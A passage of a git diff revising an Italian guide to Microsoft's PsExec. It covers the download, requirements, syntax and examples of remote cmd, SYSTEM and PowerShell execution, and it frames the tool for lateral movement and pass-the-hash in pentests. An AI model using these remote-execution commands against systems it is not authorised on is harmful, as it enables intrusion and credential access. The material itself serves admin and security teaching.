@@ -1,7 +1,7 @@
 ---
-title: 'PsExec su Windows: Download, Comandi e Guida Completa'
+title: "PsExec: download, comandi, errori e uso nel pentest"
 slug: psexec
-description: 'PsExec su Windows: download ufficiale, installazione, sintassi e comandi remoti. Guida a PowerShell, PSEXESVC.exe, Pass-the-Hash con Impacket e detection.'
+description: "PsExec spiegato bene: download ufficiale, comandi remoti, PowerShell, SYSTEM e Access denied. Poi pass the hash con Impacket, tracce nei log e difese."
 image: /psexec-windows-download-comandi-lateral-movement.webp
 draft: false
 date: 2026-02-21T00:00:00.000Z
@@ -15,163 +15,114 @@ tags:
   - Windows
   - Active Directory
   - Lateral Movement
+lastmod: 2027-01-01T00:00:00.000Z
 ---
+**PsExec è lo strumento Microsoft che esegue un comando su un altro computer Windows attraverso la rete.** Qui trovi il download ufficiale, i comandi pronti e la soluzione agli errori più comuni. Poi il lato offensivo: come si usa per il movimento laterale, anche da Kali e con il solo hash, che tracce lascia e come fermarlo.
 
-# PsExec su Windows: come funziona, comandi, esecuzione remota e tecniche offensive
+## Che cos'è PsExec e a cosa serve
 
-**PsExec** è il tool di Microsoft Sysinternals (`sysinternals psexec`) che esegue comandi e processi su computer Windows da remoto, sfruttando il protocollo `SMB`. Non serve installare nessun agent sul target: bastano credenziali amministrative valide. Nato per i system administrator, in un penetration test è uno dei modi più rapidi per passare da una macchina compromessa a un'altra, cioè per fare [movimento laterale](https://hackita.it/articoli/lateral-movement/).
+PsExec fa parte di **PsTools**, la raccolta gratuita di strumenti Sysinternals, che sono di Microsoft. Gli dai il nome di un computer e un comando: lui lo esegue là e ti riporta il risultato. Su quel computer non devi installare nulla prima.
 
-Se cerchi "cos'è psexec", "psexec download" o "come usare psexec" (`ps exec`), qui trovi tutto: download ufficiale, installazione, sintassi, comandi, esecuzione remota di CMD e PowerShell, pass the hash con Impacket, uso in Active Directory e rilevamento lato blue team.
+Un amministratore lo usa per lanciare un controllo su tante macchine o riparare un PC lontano. Chi attacca lo usa per lo stesso motivo: con una password valida passa da un computer al successivo. MITRE lo cataloga come S0029 e lo collega a gruppi come Volt Typhoon, Turla e Akira.
 
-*Usa queste tecniche solo su sistemi tuoi o con autorizzazione scritta: l'accesso abusivo a un sistema informatico è reato (art. 615-ter c.p.).*
+## PsExec download e installazione
 
-## Cos'è PsExec e come funziona
-
-PsExec è una "telnet leggera" per Windows: esegue un processo su un altro computer, con console interattiva, senza installare client sul target. Fa parte di PsTools, la suite Sysinternals di tool a riga di comando per amministrare sistemi locali e remoti.
-
-Non fa nulla di magico: usa componenti che Windows ha già.
-
-* Si connette via `SMB` (porta 445) alle share nascoste `IPC$` e `ADMIN$` del target
-* Copia il binario `PSEXESVC.exe` nella cartella Windows (la share `ADMIN$` punta a `C:\Windows`)
-* Chiede il servizio al `Service Control Manager` (tradotto: il gestore dei servizi di Windows) e lo avvia
-* Apre una `named pipe` (tradotto: canale di comunicazione tra processi) per passare input e output
-* Esegue il comando e ti restituisce l'output
-* Alla fine ferma il servizio e cancella il binario
-
-![PsExec attack flow from SMB upload to service execution](data:image/svg+xml;base64,PHN2ZyB2aWV3Qm94PSIwIDAgMTAwMCAzODAiIHhtbG5zPSJodHRwOi8vd3d3LnczLm9yZy8yMDAwL3N2ZyIgZm9udC1mYW1pbHk9IkFyaWFsLCBIZWx2ZXRpY2EsIHNhbnMtc2VyaWYiPgogIDxkZWZzPgogICAgPG1hcmtlciBpZD0iYXJyb3ciIHZpZXdCb3g9IjAgMCAxMCAxMCIgcmVmWD0iOSIgcmVmWT0iNSIgbWFya2VyV2lkdGg9IjgiIG1hcmtlckhlaWdodD0iOCIgb3JpZW50PSJhdXRvLXN0YXJ0LXJldmVyc2UiPgogICAgICA8cGF0aCBkPSJNMCwwIEwxMCw1IEwwLDEwIHoiIGZpbGw9IiNmZmZmZmYiIC8+CiAgICA8L21hcmtlcj4KICAgIDxtYXJrZXIgaWQ9ImFycm93UmVkIiB2aWV3Qm94PSIwIDAgMTAgMTAiIHJlZlg9IjkiIHJlZlk9IjUiIG1hcmtlcldpZHRoPSI4IiBtYXJrZXJIZWlnaHQ9IjgiIG9yaWVudD0iYXV0by1zdGFydC1yZXZlcnNlIj4KICAgICAgPHBhdGggZD0iTTAsMCBMMTAsNSBMMCwxMCB6IiBmaWxsPSIjZmYwMTAzIiAvPgogICAgPC9tYXJrZXI+CiAgPC9kZWZzPgogIDxyZWN0IHg9IjAiIHk9IjAiIHdpZHRoPSIxMDAwIiBoZWlnaHQ9IjM4MCIgZmlsbD0iIzZiMDAwMSIgLz4KICA8cmVjdCB4PSIyMCIgeT0iNjAiIHdpZHRoPSIxODAiIGhlaWdodD0iOTAiIGZpbGw9IiMwMDAwMDAiIHN0cm9rZT0iI2ZmMDEwMyIgc3Ryb2tlLXdpZHRoPSIyIiAvPgogIDx0ZXh0IHg9IjExMCIgeT0iOTUiIGZvbnQtc2l6ZT0iMTYiIGZvbnQtd2VpZ2h0PSI3MDAiIGZpbGw9IiNmZmZmZmYiIHRleHQtYW5jaG9yPSJtaWRkbGUiPkF0dGFja2VyPC90ZXh0PgogIDx0ZXh0IHg9IjExMCIgeT0iMTE4IiBmb250LXNpemU9IjE2IiBmb250LXdlaWdodD0iNzAwIiBmaWxsPSIjZmZmZmZmIiB0ZXh0LWFuY2hvcj0ibWlkZGxlIj5NYWNoaW5lPC90ZXh0PgogIDxyZWN0IHg9IjI0MCIgeT0iNjAiIHdpZHRoPSIyMDAiIGhlaWdodD0iOTAiIGZpbGw9IiMwMDAwMDAiIHN0cm9rZT0iI2ZmMDEwMyIgc3Ryb2tlLXdpZHRoPSIyIiAvPgogIDx0ZXh0IHg9IjM0MCIgeT0iOTUiIGZvbnQtc2l6ZT0iMTUiIGZvbnQtd2VpZ2h0PSI3MDAiIGZpbGw9IiNmZmZmZmYiIHRleHQtYW5jaG9yPSJtaWRkbGUiPlNNQiBQb3J0IDQ0NTwvdGV4dD4KICA8dGV4dCB4PSIzNDAiIHk9IjExOCIgZm9udC1zaXplPSIxNSIgZm9udC13ZWlnaHQ9IjcwMCIgZmlsbD0iI2ZmZmZmZiIgdGV4dC1hbmNob3I9Im1pZGRsZSI+QWRtaW4gU2hhcmUgVXBsb2FkPC90ZXh0PgogIDxyZWN0IHg9IjQ4MCIgeT0iNjAiIHdpZHRoPSIyMjAiIGhlaWdodD0iOTAiIGZpbGw9IiMwMDAwMDAiIHN0cm9rZT0iI2ZmMDEwMyIgc3Ryb2tlLXdpZHRoPSIyIiAvPgogIDx0ZXh0IHg9IjU5MCIgeT0iOTUiIGZvbnQtc2l6ZT0iMTUiIGZvbnQtd2VpZ2h0PSI3MDAiIGZpbGw9IiNmZmZmZmYiIHRleHQtYW5jaG9yPSJtaWRkbGUiPlNlcnZpY2UgQ29udHJvbDwvdGV4dD4KICA8dGV4dCB4PSI1OTAiIHk9IjExOCIgZm9udC1zaXplPSIxNSIgZm9udC13ZWlnaHQ9IjcwMCIgZmlsbD0iI2ZmZmZmZiIgdGV4dC1hbmNob3I9Im1pZGRsZSI+TWFuYWdlcjwvdGV4dD4KICA8cmVjdCB4PSI3NDAiIHk9IjYwIiB3aWR0aD0iMjIwIiBoZWlnaHQ9IjkwIiBmaWxsPSIjMDAwMDAwIiBzdHJva2U9IiNmZjAxMDMiIHN0cm9rZS13aWR0aD0iMiIgLz4KICA8dGV4dCB4PSI4NTAiIHk9Ijk1IiBmb250LXNpemU9IjE1IiBmb250LXdlaWdodD0iNzAwIiBmaWxsPSIjZmZmZmZmIiB0ZXh0LWFuY2hvcj0ibWlkZGxlIj5QU0VYRVNWQzwvdGV4dD4KICA8dGV4dCB4PSI4NTAiIHk9IjExOCIgZm9udC1zaXplPSIxNSIgZm9udC13ZWlnaHQ9IjcwMCIgZmlsbD0iI2ZmZmZmZiIgdGV4dC1hbmNob3I9Im1pZGRsZSI+U2VydmljZSBSdW5uaW5nPC90ZXh0PgogIDxsaW5lIHgxPSIyMDAiIHkxPSIxMDUiIHgyPSIyMzgiIHkyPSIxMDUiIHN0cm9rZT0iI2ZmZmZmZiIgc3Ryb2tlLXdpZHRoPSIyIiBtYXJrZXItZW5kPSJ1cmwoI2Fycm93KSIgLz4KICA8bGluZSB4MT0iNDQwIiB5MT0iMTA1IiB4Mj0iNDc4IiB5Mj0iMTA1IiBzdHJva2U9IiNmZmZmZmYiIHN0cm9rZS13aWR0aD0iMiIgbWFya2VyLWVuZD0idXJsKCNhcnJvdykiIC8+CiAgPGxpbmUgeDE9IjcwMCIgeTE9IjEwNSIgeDI9IjczOCIgeTI9IjEwNSIgc3Ryb2tlPSIjZmZmZmZmIiBzdHJva2Utd2lkdGg9IjIiIG1hcmtlci1lbmQ9InVybCgjYXJyb3cpIiAvPgogIDxyZWN0IHg9IjQ4MCIgeT0iMjMwIiB3aWR0aD0iMjIwIiBoZWlnaHQ9IjkwIiBmaWxsPSIjMDAwMDAwIiBzdHJva2U9IiNmZjAxMDMiIHN0cm9rZS13aWR0aD0iMyIgLz4KICA8dGV4dCB4PSI1OTAiIHk9IjI2NSIgZm9udC1zaXplPSIxNSIgZm9udC13ZWlnaHQ9IjcwMCIgZmlsbD0iI2ZmMDEwMyIgdGV4dC1hbmNob3I9Im1pZGRsZSI+RXZlbnQgSUQgNzA0NTwvdGV4dD4KICA8dGV4dCB4PSI1OTAiIHk9IjI4OCIgZm9udC1zaXplPSIxNSIgZm9udC13ZWlnaHQ9IjcwMCIgZmlsbD0iI2ZmMDEwMyIgdGV4dC1hbmNob3I9Im1pZGRsZSI+RGV0ZWN0aW9uIFBvaW50PC90ZXh0PgogIDxsaW5lIHgxPSI1OTAiIHkxPSIxNTAiIHgyPSI1OTAiIHkyPSIyMjgiIHN0cm9rZT0iI2ZmMDEwMyIgc3Ryb2tlLXdpZHRoPSIyIiBzdHJva2UtZGFzaGFycmF5PSI2LDQiIG1hcmtlci1lbmQ9InVybCgjYXJyb3dSZWQpIiAvPgogIDx0ZXh0IHg9IjEzMCIgeT0iMzUwIiBmb250LXNpemU9IjE0IiBmb250LXdlaWdodD0iNDAwIiBmaWxsPSIjZmZmZmZmIiB0ZXh0LWFuY2hvcj0ic3RhcnQiPk5hbWVkIHBpcGUgY29tbXVuaWNhdGlvbiBjYXJyaWVzIGNvbW1hbmQgb3V0cHV0IGJhY2sgdG8gdGhlIGF0dGFja2VyPC90ZXh0Pgo8L3N2Zz4K)
-
-Gli artifact lasciati sul target sono il servizio, il binario (temporaneo) e la named pipe. Sono anche il punto debole di PsExec: più avanti vedi come si rilevano.
-
-## Download PsExec: scaricare PsExec.exe da Sysinternals
-
-Il download sicuro è uno solo: la pagina ufficiale Microsoft, [learn.microsoft.com/sysinternals/downloads/psexec](https://learn.microsoft.com/en-us/sysinternals/downloads/psexec). Scarichi l'archivio `PSTools.zip` (circa 5 MB), versione attuale v2.43. Evita siti terzi: `psexec.exe` è un bersaglio classico per chi distribuisce versioni manomesse.
+Scarica solo dalla [pagina ufficiale Microsoft](https://learn.microsoft.com/en-us/sysinternals/downloads/psexec). Un `psexec.exe` preso altrove può essere stato manomesso. Da PowerShell:
 
 ```powershell
-# Download the full PSTools suite from the official Sysinternals host
 Invoke-WebRequest -Uri "https://download.sysinternals.com/files/PSTools.zip" -OutFile PSTools.zip
-
-# Extract the archive
 Expand-Archive PSTools.zip -DestinationPath C:\Tools\PSTools\
 
-# List the extracted files
-Get-ChildItem C:\Tools\PSTools\
+# Controlla la firma di Microsoft
+Get-AuthenticodeSignature C:\Tools\PSTools\PsExec64.exe | Format-List Status, SignerCertificate
 ```
 
-Nell'archivio trovi sia `PsExec.exe` sia `PsExec64.exe`: su sistemi a 64 bit puoi usare quello a 64 bit, ma anche `PsExec.exe` funziona. Microsoft indica come sistemi supportati Windows 8.1 e successivi lato client, Windows Server 2012 e successivi lato server: su Windows 7 la versione attuale non è supportata ufficialmente.
-
-### Installare PsExec e PsTools
-
-PsExec non ha un installer. Microsoft dice di copiarlo in una cartella del `PATH` e di lanciarlo:
+Non c'è un programma di installazione: copialo in una cartella del `PATH` e lancialo. Nell'archivio trovi `PsExec.exe` e `PsExec64.exe`, quello per i sistemi a 64 bit. La prima volta accetta la licenza, altrimenti uno script resta fermo ad aspettare la finestra:
 
 ```cmd
-:: Copy the executable into a folder that is already in PATH
 copy C:\Tools\PSTools\PsExec.exe C:\Windows\System32\
-
-:: First run: accept the license once so scripts do not hang on the EULA dialog
 psexec -accepteula
 ```
 
-Se usi Chocolatey, l'intera suite si installa con `choco install pstools`. PsTools contiene anche altri tool utili in un engagement, come `PsList`, `PsKill`, `PsService`, `PsLoggedOn` e `PsInfo`, che funzionano con la stessa logica `\\computer -u -p`.
+Funziona da Windows 8.1 e da Windows Server 2012 in su. Se l'antivirus lo segnala come «remote admin» non vuol dire che è infetto: Microsoft spiega che gli strumenti sono puliti, ma sono stati usati da virus.
 
-### Impacket psexec.py su Linux
+## Come funziona PsExec
 
-Per il lato offensivo, da Kali o da un'altra distro Linux, usi `psexec.py` di [Impacket](https://hackita.it/articoli/impacket/). Non è lo stesso programma: replica il comportamento con un binario open source, RemCom, al posto di `PSEXESVC.exe`.
+PsExec usa pezzi che Windows ha già: la condivisione dei file (**SMB**, porta 445) e i servizi, cioè i programmi che girano in sottofondo.
 
-```bash
-# Install Impacket from PyPI
-pip3 install impacket
+![Che cosa fa PsExec quando lanci un comando](data:image/svg+xml;base64,PHN2ZyB2aWV3Qm94PSIwIDAgNTYwIDQxNiIgeG1sbnM9Imh0dHA6Ly93d3cudzMub3JnLzIwMDAvc3ZnIiBmb250LWZhbWlseT0iQXJpYWwsIEhlbHZldGljYSwgc2Fucy1zZXJpZiIgZGF0YS1zcGVjPSJbJnF1b3Q7c2VxdWVuY2UmcXVvdDssIFsmcXVvdDtJbCB0dW8gUEMgfCBDb21wdXRlciByZW1vdG8mcXVvdDssICZxdW90OyEgMSAmZ3Q7IDIgfCBFbnRyYSBuZWxsYSBjb25kaXZpc2lvbmUgYW1taW5pc3RyYXRpdmEmcXVvdDssICZxdW90OzEgJmd0OyAyIHwgQ29waWEgaWwgZmlsZSBQU0VYRVNWQy5leGUmcXVvdDssICZxdW90OzEgJmd0OyAyIHwgQ3JlYSBlIGF2dmlhIGlsIHNlcnZpemlvIFBTRVhFU1ZDJnF1b3Q7LCAmcXVvdDsyICZndDsgMSB8IFJpbWFuZGEgaWwgcmlzdWx0YXRvIGRlbCBjb21hbmRvJnF1b3Q7XV0iPgogIDxkZWZzPgogICAgPG1hcmtlciBpZD0iYXJyb3ciIHZpZXdCb3g9IjAgMCAxMCAxMCIgcmVmWD0iOSIgcmVmWT0iNSIgbWFya2VyV2lkdGg9IjgiIG1hcmtlckhlaWdodD0iOCIgb3JpZW50PSJhdXRvLXN0YXJ0LXJldmVyc2UiPgogICAgICA8cGF0aCBkPSJNMCwwIEwxMCw1IEwwLDEwIHoiIGZpbGw9IiNmZmZmZmYiLz4KICAgIDwvbWFya2VyPgogICAgPG1hcmtlciBpZD0iYXJyb3dSZWQiIHZpZXdCb3g9IjAgMCAxMCAxMCIgcmVmWD0iOSIgcmVmWT0iNSIgbWFya2VyV2lkdGg9IjgiIG1hcmtlckhlaWdodD0iOCIgb3JpZW50PSJhdXRvLXN0YXJ0LXJldmVyc2UiPgogICAgICA8cGF0aCBkPSJNMCwwIEwxMCw1IEwwLDEwIHoiIGZpbGw9IiNmZjAxMDMiLz4KICAgIDwvbWFya2VyPgogIDwvZGVmcz4KICA8cmVjdCB3aWR0aD0iNTYwIiBoZWlnaHQ9IjQxNiIgZmlsbD0iIzZiMDAwMSIvPgogIDxsaW5lIHgxPSIxNDYiIHkxPSI3NSIgeDI9IjE0NiIgeTI9IjQwNCIgc3Ryb2tlPSIjZmZmZmZmIiBzdHJva2Utd2lkdGg9IjEiIHN0cm9rZS1kYXNoYXJyYXk9IjYsNCIvPgogIDxsaW5lIHgxPSI0MTQiIHkxPSI3NSIgeDI9IjQxNCIgeTI9IjQwNCIgc3Ryb2tlPSIjZmZmZmZmIiBzdHJva2Utd2lkdGg9IjEiIHN0cm9rZS1kYXNoYXJyYXk9IjYsNCIvPgogIDxyZWN0IHg9IjE0NS44OTIiIHk9Ijg5IiB3aWR0aD0iMjY4LjIxNyIgaGVpZ2h0PSI1OCIgcng9IjYiIGZpbGw9IiMwMDAwMDAiLz4KICA8dGV4dCB4PSIyODAiIHk9IjExMSIgdGV4dC1hbmNob3I9Im1pZGRsZSIgZm9udC1zaXplPSIxOCIgZm9udC13ZWlnaHQ9IjcwMCIgZmlsbD0iI2ZmMDEwMyI+MS4gRW50cmEgbmVsbGEgY29uZGl2aXNpb25lPC90ZXh0PgogIDx0ZXh0IHg9IjI4MCIgeT0iMTM0IiB0ZXh0LWFuY2hvcj0ibWlkZGxlIiBmb250LXNpemU9IjE4IiBmb250LXdlaWdodD0iNzAwIiBmaWxsPSIjZmYwMTAzIj5hbW1pbmlzdHJhdGl2YTwvdGV4dD4KICA8bGluZSB4MT0iMTQ2IiB5MT0iMTYxIiB4Mj0iNDEwIiB5Mj0iMTYxIiBzdHJva2U9IiNmZjAxMDMiIHN0cm9rZS13aWR0aD0iMyIgbWFya2VyLWVuZD0idXJsKCNhcnJvd1JlZCkiLz4KICA8cmVjdCB4PSIxMjcuNzg3IiB5PSIxODUiIHdpZHRoPSIzMDQuNDI2IiBoZWlnaHQ9IjM1IiByeD0iNiIgZmlsbD0iIzAwMDAwMCIvPgogIDx0ZXh0IHg9IjI4MCIgeT0iMjA3IiB0ZXh0LWFuY2hvcj0ibWlkZGxlIiBmb250LXNpemU9IjE4IiBmb250LXdlaWdodD0iNjAwIiBmaWxsPSIjZmZmZmZmIj4yLiBDb3BpYSBpbCBmaWxlIFBTRVhFU1ZDLmV4ZTwvdGV4dD4KICA8bGluZSB4MT0iMTQ2IiB5MT0iMjM0IiB4Mj0iNDEwIiB5Mj0iMjM0IiBzdHJva2U9IiNmZmZmZmYiIHN0cm9rZS13aWR0aD0iMyIgbWFya2VyLWVuZD0idXJsKCNhcnJvdykiLz4KICA8cmVjdCB4PSI5MC4wMzc2IiB5PSIyNTgiIHdpZHRoPSIzNzkuOTI1IiBoZWlnaHQ9IjM1IiByeD0iNiIgZmlsbD0iIzAwMDAwMCIvPgogIDx0ZXh0IHg9IjI4MCIgeT0iMjgwIiB0ZXh0LWFuY2hvcj0ibWlkZGxlIiBmb250LXNpemU9IjE4IiBmb250LXdlaWdodD0iNjAwIiBmaWxsPSIjZmZmZmZmIj4zLiBDcmVhIGUgYXZ2aWEgaWwgc2Vydml6aW8gUFNFWEVTVkM8L3RleHQ+CiAgPGxpbmUgeDE9IjE0NiIgeTE9IjMwNyIgeDI9IjQxMCIgeTI9IjMwNyIgc3Ryb2tlPSIjZmZmZmZmIiBzdHJva2Utd2lkdGg9IjMiIG1hcmtlci1lbmQ9InVybCgjYXJyb3cpIi8+CiAgPHJlY3QgeD0iMTA2Ljk4NiIgeT0iMzMxIiB3aWR0aD0iMzQ2LjAyNyIgaGVpZ2h0PSIzNSIgcng9IjYiIGZpbGw9IiMwMDAwMDAiLz4KICA8dGV4dCB4PSIyODAiIHk9IjM1MyIgdGV4dC1hbmNob3I9Im1pZGRsZSIgZm9udC1zaXplPSIxOCIgZm9udC13ZWlnaHQ9IjYwMCIgZmlsbD0iI2ZmZmZmZiI+NC4gUmltYW5kYSBpbCByaXN1bHRhdG8gZGVsIGNvbWFuZG88L3RleHQ+CiAgPGxpbmUgeDE9IjQxNCIgeTE9IjM4MCIgeDI9IjE1MCIgeTI9IjM4MCIgc3Ryb2tlPSIjZmZmZmZmIiBzdHJva2Utd2lkdGg9IjMiIG1hcmtlci1lbmQ9InVybCgjYXJyb3cpIi8+CiAgPHJlY3QgeD0iMjAiIHk9IjI0IiB3aWR0aD0iMjUyIiBoZWlnaHQ9IjUxIiByeD0iOCIgZmlsbD0iIzAwMDAwMCIgc3Ryb2tlPSIjZmZmZmZmIiBzdHJva2Utd2lkdGg9IjIiLz4KICA8dGV4dCB4PSIxNDYiIHk9IjU2LjUiIHRleHQtYW5jaG9yPSJtaWRkbGUiIGZvbnQtc2l6ZT0iMjAiIGZvbnQtd2VpZ2h0PSI3MDAiIGZpbGw9IiNmZmZmZmYiPklsIHR1byBQQzwvdGV4dD4KICA8cmVjdCB4PSIyODgiIHk9IjI0IiB3aWR0aD0iMjUyIiBoZWlnaHQ9IjUxIiByeD0iOCIgZmlsbD0iIzAwMDAwMCIgc3Ryb2tlPSIjZmZmZmZmIiBzdHJva2Utd2lkdGg9IjIiLz4KICA8dGV4dCB4PSI0MTQiIHk9IjU2LjUiIHRleHQtYW5jaG9yPSJtaWRkbGUiIGZvbnQtc2l6ZT0iMjAiIGZvbnQtd2VpZ2h0PSI3MDAiIGZpbGw9IiNmZmZmZmYiPkNvbXB1dGVyIHJlbW90bzwvdGV4dD4KPC9zdmc+Cg==)
 
-# Or install from source
-git clone https://github.com/fortra/impacket.git
-cd impacket
-pip3 install .
+Il risultato torna attraverso una **named pipe**, un canale con un nome che due programmi usano per parlarsi. Alla fine il servizio viene tolto. Non c'è un interruttore per abilitare PsExec: sul computer remoto devono esserci tre cose.
 
-# Show the options
-psexec.py -h
-```
+- **La porta 445 aperta** verso il computer remoto.
+- **Un account amministratore** su quel computer. Essere Domain Admin non serve.
+- **La condivisione `ADMIN$`** raggiungibile e scrivibile: è la cartella `C:\Windows` vista dalla rete, che Windows crea da solo.
 
-## Requisiti, SMB e porta 445
-
-Sul target servono la porta 445/TCP aperta, credenziali di un amministratore locale (o di dominio) e una share `ADMIN$` raggiungibile e scrivibile.
-
-| Requisito     | Dettaglio                               |
-| ------------- | --------------------------------------- |
-| Porta 445/TCP | `SMB`, quella che usi quasi sempre      |
-| Porta 139/TCP | Alternativa su Impacket con `-port 139` |
-| Credenziali   | Administrator locale o Domain Admin     |
-| Share         | `ADMIN$` raggiungibile e scrivibile     |
-| SMB signing   | Non blocca PsExec, ferma solo il relay  |
-
-```bash
-# Check that SMB is reachable
-nc -zv 192.168.10.50 445
-
-# List shares with valid credentials
-smbclient -L //192.168.10.50 -U administrator
-```
-
-### Windows Admin Shares
-
-Le `Windows Admin Shares` (tradotto: condivisioni amministrative) sono share nascoste create da Windows in automatico: `C$` (la radice del disco), `ADMIN$` (la cartella `C:\Windows`) e `IPC$` (usata per le named pipe). Vi accedono solo gli amministratori. PsExec scrive `PSEXESVC.exe` in `ADMIN$` e comunica tramite `IPC$`: se uno dei due è bloccato, PsExec non parte. Puoi testare l'accesso prima di lanciarlo, e ti conferma anche se le credenziali sono valide:
+Per controllarle tutte insieme prova a collegarti alla condivisione. L'asterisco fa comparire la richiesta della password, che così non resta scritta:
 
 ```cmd
-net use \\192.168.10.50\ADMIN$ /user:CORP\administrator Summer2026!
+net use \\192.168.10.50\ADMIN$ /user:CORP\administrator *
 ```
 
-### Autenticazione NTLM e Service Execution
+I dettagli del protocollo sono nella guida a [SMB e alla porta 445](/articoli/smb/).
 
-Sopra SMB l'autenticazione avviene con Kerberos oppure con `NTLM`. Se ti colleghi per indirizzo IP e non per nome host, di solito il client ripiega su NTLM: è il caso tipico di un pentest. In NTLM il "segreto" usato per autenticarsi è l'hash della password, ed è per questo che funziona il [pass the hash](https://hackita.it/articoli/pass-the-hash/): se hai l'hash, non ti serve la password.
+## Comandi PsExec: sintassi ed esempi
 
-Dopo l'autenticazione, PsExec fa quella che in gergo si chiama `Service Execution` (tradotto: esecuzione tramite servizio): crea un servizio sul target chiamando il Service Control Manager via RPC sulla pipe `\pipe\svcctl`, e il servizio lancia il tuo comando come SYSTEM o con l'utente scelto. Lo stesso meccanismo è alla base di Impacket `psexec.py`, di [smbexec](https://hackita.it/articoli/smbexec/) e del modulo Metasploit. Per approfondire il protocollo c'è l'articolo su [SMB](https://hackita.it/articoli/smb/).
-
-## Sintassi e parametri di PsExec
+Prima il computer, poi le opzioni, alla fine il comando da eseguire:
 
 ```cmd
-psexec [\\computer[,computer2[,...] | @file]] [-u user [-p password]] [-s|-e] [-i [session]] [-c [-f|-v]] [-d] [-r servicename] [-h] [-l] [-w directory] [-n timeout] [-accepteula] [-nobanner] cmd [arguments]
+psexec \\computer [opzioni] comando [argomenti]
 ```
 
-| Parametro       | Funzione                                                                                               |
-| --------------- | ------------------------------------------------------------------------------------------------------ |
-| `\\computer`    | Hostname o IP del target. Omesso = esecuzione locale. Con `\\*` esegue su tutti i computer del dominio |
-| `@file`         | Esegue il comando su ogni host elencato nel file                                                       |
-| `-u` / `-p`     | Username e password. Senza `-p` la password viene chiesta in modo nascosto                             |
-| `-s`            | Esegue il processo come SYSTEM                                                                         |
-| `-i [sessione]` | Fa interagire il processo con il desktop della sessione indicata                                       |
-| `-c`            | Copia l'eseguibile locale sul target prima di lanciarlo                                                |
-| `-f`            | Forza la copia anche se il file esiste già                                                             |
-| `-v`            | Copia solo se il file locale è più recente                                                             |
-| `-d`            | Non attende la fine del processo                                                                       |
-| `-r nome`       | Nome custom del servizio                                                                               |
-| `-h`            | Su Vista e successivi usa il token elevato dell'account, se disponibile                                |
-| `-l`            | Esegue come utente limitato                                                                            |
-| `-w directory`  | Imposta la working directory remota                                                                    |
-| `-n secondi`    | Timeout di connessione                                                                                 |
-| `-e`            | Non carica il profilo dell'account                                                                     |
-| `-x`            | Mostra la UI sul desktop sicuro di Winlogon (solo locale)                                              |
-| `-a n,n`        | Fissa l'affinità su CPU specifiche                                                                     |
-| `-accepteula`   | Salta la finestra dell'EULA                                                                            |
-| `-nobanner`     | Niente banner iniziale                                                                                 |
+| Opzione | Che cosa fa |
+| --- | --- |
+| `-u` e `-p` | Utente e password. Senza `-p` la password viene chiesta e non si vede |
+| `-s` | Esegue come SYSTEM, l'account più potente della macchina |
+| `-h` | Usa i diritti di amministratore completi, se l'account li ha |
+| `-i` | Mostra il programma sul desktop della sessione indicata |
+| `-c` | Copia prima il tuo programma sul computer remoto |
+| `-d` | Non aspetta che il programma finisca |
+| `-l` | Esegue con i diritti di un utente limitato |
+| `-w` | Cartella di lavoro sul computer remoto |
+| `-n` | Secondi di attesa per la connessione |
+| `-r` | Cambia il nome del servizio |
+| `-accepteula`, `-nobanner` | Niente finestra della licenza, niente intestazione |
 
-Due note pratiche. Senza `-u`, il processo gira con il tuo account ma senza accesso alle risorse di rete (impersonation); con `-u DOMINIO\utente` ottieni anche l'accesso alla rete. Microsoft precisa che password e comando viaggiano cifrati verso il target, ma la password che scrivi con `-p` resta nella riga di comando locale: finisce nella cronologia e nei log di creazione processo (Event ID 4688, Sysmon 1). In un engagement vero preferisci farla chiedere in modo nascosto, omettendo `-p`.
+Evita `-p` quando puoi. In rete la password viaggia cifrata, ma sul tuo PC resta nella riga di comando, che i registri di Windows possono salvare.
 
-## Comandi PsExec: esempi pratici
+### Aprire un prompt dei comandi remoto
 
-### Comando singolo
+È l'uso più comune: una finestra `cmd` che lavora sull'altro computer.
 
 ```cmd
-PsExec.exe \\192.168.10.50 -u CORP\administrator -p Summer2026! -accepteula whoami
+PsExec.exe \\192.168.10.50 -u CORP\administrator cmd.exe
 ```
 
-```text
-Starting whoami on 192.168.10.50...
-whoami exited on 192.168.10.50 with error code 0.
-corp\administrator
-```
-
-### Esecuzione come SYSTEM
+Scrivi `hostname` per essere sicuro di dove ti trovi, ed `exit` per uscire. Se ti basta un comando, mettilo in fondo:
 
 ```cmd
-PsExec.exe \\192.168.10.50 -u CORP\administrator -p Summer2026! -s cmd.exe
+:: Configurazione di rete
+PsExec.exe \\192.168.10.50 -u CORP\administrator ipconfig /all
+
+:: Chi è collegato
+PsExec.exe \\192.168.10.50 -u CORP\administrator query user
+
+:: Con una pipe serve cmd /c
+PsExec.exe \\192.168.10.50 -u CORP\administrator cmd /c "dir C:\Users | findstr /i admin"
+```
+
+Senza `-u` il comando gira con il tuo account, ma da lì non raggiunge altre risorse di rete. Se deve leggere una cartella condivisa, indica l'utente con `-u`.
+
+### PsExec come SYSTEM o come amministratore
+
+Con `-s` il comando gira come **SYSTEM**. Serve per quello che nemmeno un amministratore può toccare, per esempio le chiavi di registro SAM e SECURITY. Funziona anche sul tuo PC, se non indichi un computer:
+
+```cmd
+:: Prompt come SYSTEM sul computer remoto
+PsExec.exe \\192.168.10.50 -u CORP\administrator -s cmd.exe
+
+:: Registro di sistema come SYSTEM sul tuo PC
+psexec -i -d -s c:\windows\regedit.exe
 ```
 
 ```text
@@ -179,123 +130,114 @@ C:\Windows\system32> whoami
 nt authority\system
 ```
 
-Con `-s` il processo parte come SYSTEM: privilegi massimi sulla macchina, incluso l'accesso a LSASS. Questa è la differenza fondamentale rispetto a un semplice account amministratore.
+Per i diritti completi del tuo account, senza diventare SYSTEM, usa `-h`. Per il secondo esempio apri il prompt con «Esegui come amministratore».
 
-### Più target in una volta
+### PsExec con PowerShell
 
-```cmd
-echo 192.168.10.51 > targets.txt
-echo 192.168.10.52 >> targets.txt
-PsExec.exe @targets.txt -u CORP\administrator -p Summer2026! hostname
-```
-
-### Sessione interattiva sul desktop
-
-Il parametro `-i` serve quando il programma deve apparire sul desktop della sessione del target (per esempio un'applicazione grafica). Per una normale shell da riga di comando non serve.
+PowerShell è un programma come gli altri: lo metti al posto di `cmd.exe`. Per uno script, copialo prima sul computer remoto e indica il percorso intero, perché `-c` copia solo programmi eseguibili:
 
 ```cmd
-PsExec.exe \\192.168.10.50 -u CORP\administrator -p Summer2026! -i 1 notepad.exe
-```
+:: Un comando solo
+PsExec.exe \\192.168.10.50 -u CORP\administrator powershell.exe -NoProfile -Command "Get-Process | Select-Object -First 5"
 
-## PsExec Remote Command Prompt: eseguire CMD da remoto
-
